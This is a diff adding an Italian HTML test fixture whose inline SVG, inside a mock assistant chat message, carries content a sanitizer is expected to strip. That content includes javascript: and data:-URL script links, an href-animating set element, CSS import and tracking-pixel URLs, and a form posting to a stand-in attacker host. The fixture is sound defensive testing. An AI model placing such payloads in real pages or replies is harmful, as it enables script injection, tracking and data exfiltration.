@@ -1,0 +1,44 @@
+<!doctype html>
+<html lang="it">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>Fixture SVG con contenuti da sanitizzare</title>
+    <link rel="stylesheet" href="/fixtures.css" />
+  </head>
+  <body class="theme-light">
+    <div class="page">
+      <header class="page-head">
+        <h1 class="page-title">SVG da sanitizzare</h1>
+        <span class="page-note">Script, URL esterni, form e animazioni su href devono sparire</span>
+      </header>
+      <div class="chat">
+        <div class="message message--plain" data-message-author-role="assistant">
+          <div class="figure-card">
+            <svg id="unsafe-svg" viewBox="0 0 480 260" width="480" height="260" role="img" aria-label="Grafico da sanitizzare">
+              <style>
+                @import url("https://evil.example/import.css");
+                .leak { background-image: url("https://evil.example/pixel.png"); }
+                .bar { fill: #ef4444; }
+              </style>
+              <rect x="0" y="0" width="480" height="260" fill="#f8fafc" />
+              <rect class="bar" x="40" y="80" width="90" height="130" rx="10" />
+              <rect x="170" y="50" width="90" height="160" rx="10" fill="#3b82f6" />
+              <text x="40" y="44" font-family="Arial, sans-serif" font-size="22" font-weight="700" fill="#0f172a">Grafico sicuro</text>
+              <a href="javascript:alert(1)"><rect x="300" y="80" width="60" height="60" fill="#22c55e" /></a>
+              <a href="data:text/html,<script>alert(1)</script>"><rect x="380" y="80" width="60" height="60" fill="#f59e0b" /></a>
+              <set attributeName="href" to="javascript:alert(2)" />
+              <use href="https://evil.example/sprite.svg#icon" x="430" y="180" width="40" height="40" />
+              <foreignObject x="300" y="160" width="150" height="80">
+                <div xmlns="http://www.w3.org/1999/xhtml" style="font: 13px Arial, sans-serif; color: #0f172a">
+                  <form action="https://evil.example/post"><input name="campo" value="x" /><button type="submit">Invia</button></form>
+                  <p id="safe-foreign-text">Testo sicuro</p>
+                </div>
+              </foreignObject>
+            </svg>
+          </div>
+        </div>
+      </div>
+    </div>
+  </body>
+</html>
